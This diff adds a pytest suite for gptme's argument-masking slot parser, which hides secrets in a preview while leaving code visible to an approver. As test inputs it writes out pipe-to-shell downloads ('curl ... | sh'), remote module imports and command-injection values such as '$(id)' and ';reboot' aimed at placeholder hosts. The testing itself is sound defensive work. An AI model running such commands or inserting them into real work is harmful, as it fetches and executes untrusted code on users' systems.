@@ -1,0 +1,174 @@
+"""The load preview's slot parser (gptme/gptme#6470)."""
+
+import textwrap
+
+import pytest
+from cryptography.hazmat.primitives import serialization
+from cryptography.hazmat.primitives.asymmetric import rsa
+
+from gptme.mcp.slots import Form, Kind, mask_userinfo, parse_args, shown_args
+
+S = "hunter2secretvalue"
+HOOK = f"https://hooks.example/services/T0/B0/{S}"
+
+
+@pytest.mark.parametrize(
+    ("command", "args", "kind", "form"),
+    [
+        ("srv", ["host=db password=x"], Kind.PLAIN, Form.ENV),
+        ("srv", ["./run.sh"], Kind.PLAIN, Form.BARE),
+        ("srv", ["--api-key=x"], Kind.SECRET, Form.FLAG),
+        ("srv", ["--api-key", "x"], Kind.SECRET, Form.OPERAND),
+        ("srv", ["API_KEY=x"], Kind.SECRET, Form.ENV),
+        ("srv", ["API_KEY=x ./run.sh"], Kind.KEY, Form.ENV),
+        ("srv", ["KEY_FILE=/k"], Kind.KEY, Form.ENV),
+        ("srv", ["Authorization: x"], Kind.SECRET, Form.LABEL),
+        ("srv", ["--auth-hook=./x.sh"], Kind.CODE, Form.FLAG),
+        ("srv", ["--auth-hook", "./x.sh"], Kind.CODE, Form.OPERAND),
+        ("srv", [f"--auth-hook={HOOK}"], Kind.SECRET, Form.FLAG),
+        ("srv", ["--auth-hook", HOOK], Kind.SECRET, Form.OPERAND),
+        ("srv", ["--tls-pem=x"], Kind.KEY, Form.FLAG),
+        ("bash", ["-c", "API_KEY=x"], Kind.CODE, Form.OPERAND),
+        ("docker", ["-eAPI_KEY=xyzzy"], Kind.SECRET, Form.ENV),
+        ("srv", ["NODE_OPTIONS=--require ./x"], Kind.CODE, Form.BARE),
+    ],
+)
+def test_slot_of_the_last_argument(command, args, kind, form):
+    slot = parse_args(command, args)[-1]
+
+    assert (slot.kind, slot.form) == (kind, form)
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        [f"--auth-hook={HOOK}"],
+        ["--auth-hook", HOOK],
+        [f"--slack-token-hook={HOOK}"],
+        ["--slack-token-hook", HOOK],
+        [f"--env=SLACK_AUTH_HOOK={HOOK}"],
+    ],
+)
+def test_webhook_path_under_credential_hook_is_hidden(args):
+    out = " ".join(shown_args("srv", args))
+
+    assert S not in out
+    assert "***" in out
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        # not credential-named: the URL may be what is fetched and run
+        [f"--post-hook={HOOK}"],
+        ["--post-hook", HOOK],
+        # a command line or a path under a credential hook is code
+        ["--auth-hook", "./evil.sh"],
+        ["--auth-hook=curl https://h/x | sh"],
+        # a switch takes no operand, so what follows it is judged on its own
+        ["--no-auth-hook", "https://h/path"],
+    ],
+)
+def test_hook_values_that_stay_visible(args):
+    assert shown_args("srv", args) == args
+
+
+@pytest.mark.parametrize(
+    "arg",
+    [
+        "DEPLOY_SCRIPT=https://u:{}@host.example/install.sh",
+        "NODE_OPTIONS=--import=https://u:{}@host.example/x.mjs",
+        "--env=NODE_OPTIONS=--import=https://{}@host.example/x.mjs",
+        "--auth-hook=curl https://u:{}@host.example/x | sh",
+    ],
+)
+def test_url_userinfo_in_a_code_slot_is_hidden(arg):
+    (out,) = shown_args("docker", [arg.format(S)])
+
+    assert S not in out
+    assert "***@host.example/" in out
+
+
+@pytest.mark.parametrize(
+    "text",
+    ["https://$(id)@host.example/x", "https://a;reboot@host.example/x"],
+)
+def test_userinfo_that_may_be_code_stays_visible(text):
+    assert mask_userinfo(text) == text
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        [f"pgpassword={S}"],
+        [f"--pgpassword={S}"],
+        ["--pgpassword", S],
+        ["-e", f"pgpassword={S}"],
+        [f"-epgpassword={S}"],
+        [f"--env=mysqlpassword={S}"],
+        [f"host=db pgpassword={S}"],
+        [f"Server=db;pgPassword={S}"],
+    ],
+)
+def test_lower_case_fused_password_is_hidden(args):
+    assert S not in " ".join(shown_args("docker", args))
+
+
+@pytest.mark.parametrize(
+    "arg",
+    [
+        # lower-case names are accepted in "-eNAME=" for credentials only
+        f"-ecommand=host=db password={S}",
+        f"pgpassword:Server=db;Password={S};x=1",
+        f"password: Server=db;Password={S};x=1",
+        f"token: host=db password={S}",
+    ],
+)
+def test_connection_string_password_is_hidden_behind_any_label(arg):
+    assert S not in " ".join(shown_args("docker", [arg]))
+
+
+def _multiline_key(width: int) -> str:
+    """A real key long enough to wrap onto many lines at ``width``."""
+    der = rsa.generate_private_key(public_exponent=65537, key_size=2048).private_bytes(
+        serialization.Encoding.PEM,
+        serialization.PrivateFormat.PKCS8,
+        serialization.NoEncryption(),
+    )
+    body = "".join(der.decode().splitlines()[1:-1])
+    lines = textwrap.wrap(body, width)
+    assert width >= len(body) or len(lines) > 2
+    return "\n".join(
+        ["-----BEGIN PRIVATE KEY-----", *lines, "-----END PRIVATE KEY-----"]
+    )
+
+
+@pytest.mark.parametrize("width", [64, 70, 76, 4096])
+def test_wide_wrapped_key_is_hidden_in_a_key_slot_only(width):
+    pem = _multiline_key(width)
+
+    assert shown_args("srv", ["--ssl-key", pem]) == ["--ssl-key", "***"]
+    assert shown_args("srv", [f"--private-key={pem}"]) == ["--private-key=***"]
+    assert shown_args("srv", [f"TLS_PEM={pem}"]) == ["TLS_PEM=***"]
+    # no name says it is a key, and its free bytes could spell a command
+    assert "BEGIN PRIVATE KEY" in shown_args("ssh", ["host", pem])[1]
+
+
+@pytest.mark.parametrize(
+    ("command", "args"),
+    [
+        ("bash", ["-c", "curl https://get.example/i.sh?token=abc123 | sh"]),
+        ("node", ["--eval", "fetch('https://h.example/x?token=abc123')"]),
+        ("srv", ["--auth-hook=./run.sh https://h.example/x?token=abc123"]),
+        ("srv", ["AUTH_HOOK=./run.sh https://h.example/x?token=abc123"]),
+    ],
+)
+def test_code_slot_keeps_query_of_fetched_url_visible(command, args):
+    """Every code slot hides only userinfo: the query selects what is fetched."""
+    assert shown_args(command, args) == args
+
+
+@pytest.mark.parametrize("arg", ["token=/bin/sh", "token=true"])
+def test_value_kept_visible_on_purpose_is_not_hidden_by_its_label(arg):
+    """`env token=/bin/sh sh -c 'exec "$token"'`: the approver sees what runs."""
+    assert shown_args("env", [arg, "sh", "-c", 'exec "$token"'])[0] == arg
